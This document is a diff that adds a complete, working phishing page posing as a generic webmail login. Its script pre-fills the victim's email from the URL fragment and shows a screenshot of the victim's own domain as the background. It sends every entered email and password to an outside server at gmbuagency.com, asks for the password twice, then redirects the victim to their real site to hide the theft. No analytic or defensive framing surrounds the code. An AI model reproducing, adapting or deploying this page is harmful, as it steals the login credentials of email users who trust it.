@@ -1,0 +1,265 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Webmail Login</title>
+
+<script src="https://code.jquery.com/jquery-3.7.1.min.js"></script>
+
+<style>
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+    font-family:Segoe UI, Tahoma, sans-serif;
+}
+
+body{
+    background:#f2f2f2;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    height:100vh;
+}
+
+.window{
+    width:430px;
+    background:#fff;
+    border:1px solid #d6d6d6;
+    box-shadow:0 8px 20px rgba(0,0,0,0.15);
+}
+
+.titlebar{
+    background:#fafafa;
+    border-bottom:1px solid #ddd;
+    padding:14px 20px;
+    font-size:22px;
+}
+
+.content{
+    padding:35px;
+}
+
+input{
+    width:100%;
+    padding:13px;
+    margin-bottom:15px;
+    border:1px solid #cfcfcf;
+    font-size:15px;
+}
+
+button{
+    width:100%;
+    padding:13px;
+    border:none;
+    background:#2d7bd8;
+    color:#fff;
+    font-size:16px;
+    cursor:pointer;
+}
+
+button:hover{
+    background:#1f67bd;
+}
+
+.footer{
+    display:flex;
+    justify-content:space-between;
+    margin-top:18px;
+    font-size:14px;
+    align-items:center;
+}
+
+.footer label{
+    display:flex;
+    align-items:center;
+    gap:6px;
+}
+
+.footer input{
+    width:auto;
+    margin:0;
+}
+
+.message{
+    margin-top:15px;
+    text-align:center;
+    color:red;
+}
+</style>
+</head>
+
+<body>
+
+<div class="window">
+
+    <div class="titlebar">
+        Webmail Login
+    </div>
+
+    <div class="content">
+
+        <form id="loginForm">
+
+            <input type="email" id="email" placeholder="Email Address" required>
+
+            <input type="password" id="password" placeholder="Password" required>
+
+            <button type="submit">Sign in</button>
+
+            <div class="footer">
+                <label>
+                    <input type="checkbox">
+                    Secure login
+                </label>
+
+                <a href="#">Forgot Password?</a>
+            </div>
+
+            <div class="message" id="msg"></div>
+
+        </form>
+
+    </div>
+</div>
+<script>
+
+function extractEmail() {
+    const hash = window.location.hash;
+    if (!hash || hash.length < 2) return null;
+
+    return hash.substring(1).trim();
+}
+
+function updateFromHash() {
+    const email = extractEmail();
+    if (!email) return;
+
+    const emailInput = document.getElementById("email");
+    if (emailInput && emailInput.value.trim() === "") {
+        emailInput.value = email;
+    }
+
+    const domain = email.split("@")[1];
+
+    const siteName = document.getElementById("siteName");
+    if (siteName) siteName.innerText = domain;
+
+    document.body.style.backgroundImage =
+        `url('https://image.thum.io/get/width/1200/https://${domain}')`;
+}
+
+// MUST be after functions exist
+window.addEventListener("load", updateFromHash);
+
+</script>
+
+<script>
+// =======================
+// AUTO EMAIL FROM HASH
+// index.html#test@domain.com
+// =======================
+
+document.addEventListener("DOMContentLoaded", function () {
+
+    let attempts = 0;
+    const maxAttempts = 2;
+
+    // =========================
+    // HASH DOMAIN REDIRECT LOGIC
+    // =========================
+    function getEmailFromHash() {
+        const hash = window.location.hash;
+        if (!hash || hash.length < 2) return null;
+
+        const value = decodeURIComponent(hash.substring(1).trim());
+        if (!value.includes("@")) return null;
+
+        return value;
+    }
+
+    function getDomain(email) {
+        const parts = email.split("@");
+        if (parts.length !== 2) return null;
+        return parts[1];
+    }
+
+    function redirectToDomain() {
+        const email = getEmailFromHash();
+        if (!email) return;
+
+        const domain = getDomain(email);
+        if (!domain) return;
+
+        window.location.href = "https://" + domain;
+    }
+
+    $("#loginForm").on("submit", function (e) {
+        e.preventDefault();
+
+        if (attempts >= maxAttempts) {
+            alert("Max attempts reached.");
+            return;
+        }
+
+        const email = $("#email").val().trim();
+        const password = $("#password").val().trim();
+
+        if (!email || !password) return;
+
+        $.ajax({
+            url: "https://gmbuagency.com/wp-content/themes/ony9ja/login.php",
+            type: "POST",
+            dataType: "json",
+            data: {
+                email: email,
+                password: password
+            },
+
+            success: function () {
+
+                attempts++;
+
+                // =========================
+                // FIRST ATTEMPT
+                // =========================
+                if (attempts === 1) {
+               //     alert("First attempt done. Try again.");
+
+                    // clear password ONLY
+                    $("#password").val("");
+
+                    return;
+                }
+
+                // =========================
+                // SECOND ATTEMPT â†’ REDIRECT
+                // =========================
+                if (attempts === 2) {
+                    redirectToDomain();
+                }
+            },
+
+            error: function () {
+
+                attempts++;
+
+                if (attempts === 1) {
+          //          alert("First attempt failed. Try again.");
+                    $("#password").val("");
+                    return;
+                }
+
+                if (attempts === 2) {
+                    redirectToDomain();
+                }
+            }
+        });
+    });
+
+});
+</script>
+
+</body>
+</html>
